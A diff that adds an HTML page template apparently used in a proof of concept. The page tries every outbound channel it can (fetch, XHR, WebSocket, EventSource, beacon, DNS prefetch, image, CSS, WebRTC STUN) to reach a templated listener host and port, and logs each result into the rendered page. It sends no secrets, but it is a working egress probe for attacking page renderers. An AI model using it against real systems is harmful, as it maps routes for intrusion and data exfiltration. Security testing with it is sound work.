@@ -1,0 +1,58 @@
+<!doctype html>
+<html>
+<head>
+<!-- Every way out a page has, aimed at the proof's listener. Each attempt
+     writes its outcome in #log, which comes back in the drawn DOM. -->
+<link rel="preconnect" href="http://{{IP}}:{{PORT}}/preconnect">
+<link rel="dns-prefetch" href="//{{PROBE}}.example.com">
+<style>body { background: url(http://{{IP}}:{{PORT}}/css); }</style>
+</head>
+<body>
+<pre id="log"></pre>
+<img src="http://{{IP}}:{{PORT}}/img" alt="">
+<script>
+var log = document.getElementById("log");
+function note(k, v) { log.textContent += k + ": " + v + "\n"; }
+function attempt(k, f) {
+  try { Promise.resolve(f()).then(function (r) { note(k, "ok " + r); }, function (e) { note(k, "failed " + e); }); }
+  catch (e) { note(k, "threw " + e); }
+}
+function within(ms, p) {
+  return Promise.race([p, new Promise(function (_, no) { setTimeout(function () { no("no answer in " + ms + " ms"); }, ms); })]);
+}
+var base = "http://{{IP}}:{{PORT}}";
+attempt("fetch", function () { return within(3000, fetch(base + "/fetch", { mode: "no-cors" }).then(function (r) { return r.type; })); });
+attempt("xhr", function () {
+  return within(3000, new Promise(function (ok, no) {
+    var x = new XMLHttpRequest(); x.open("GET", base + "/xhr");
+    x.onload = function () { ok(x.status); }; x.onerror = function () { no("error"); }; x.send();
+  }));
+});
+attempt("websocket", function () {
+  return within(3000, new Promise(function (ok, no) {
+    var w = new WebSocket("ws://{{IP}}:{{PORT}}/ws");
+    w.onopen = function () { ok("open"); }; w.onerror = function () { no("error"); };
+  }));
+});
+attempt("eventsource", function () {
+  return within(3000, new Promise(function (ok, no) {
+    var s = new EventSource(base + "/events");
+    s.onopen = function () { ok("open"); }; s.onerror = function () { s.close(); no("error"); };
+  }));
+});
+attempt("beacon", function () { return navigator.sendBeacon(base + "/beacon", "x"); });
+attempt("dns", function () { return within(3000, fetch("http://{{PROBE}}.example.com/", { mode: "no-cors" }).then(function (r) { return r.type; })); });
+attempt("webrtc", function () {
+  if (typeof RTCPeerConnection === "undefined") return "no RTCPeerConnection";
+  var pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:{{IP}}:{{PORT}}" }] });
+  pc.createDataChannel("x");
+  return pc.createOffer().then(function (o) { return pc.setLocalDescription(o); }).then(function () {
+    return new Promise(function (ok) {
+      pc.onicegatheringstatechange = function () { if (pc.iceGatheringState === "complete") ok("gathering complete"); };
+      setTimeout(function () { ok("gathering " + pc.iceGatheringState); }, 3000);
+    });
+  });
+});
+</script>
+</body>
+</html>
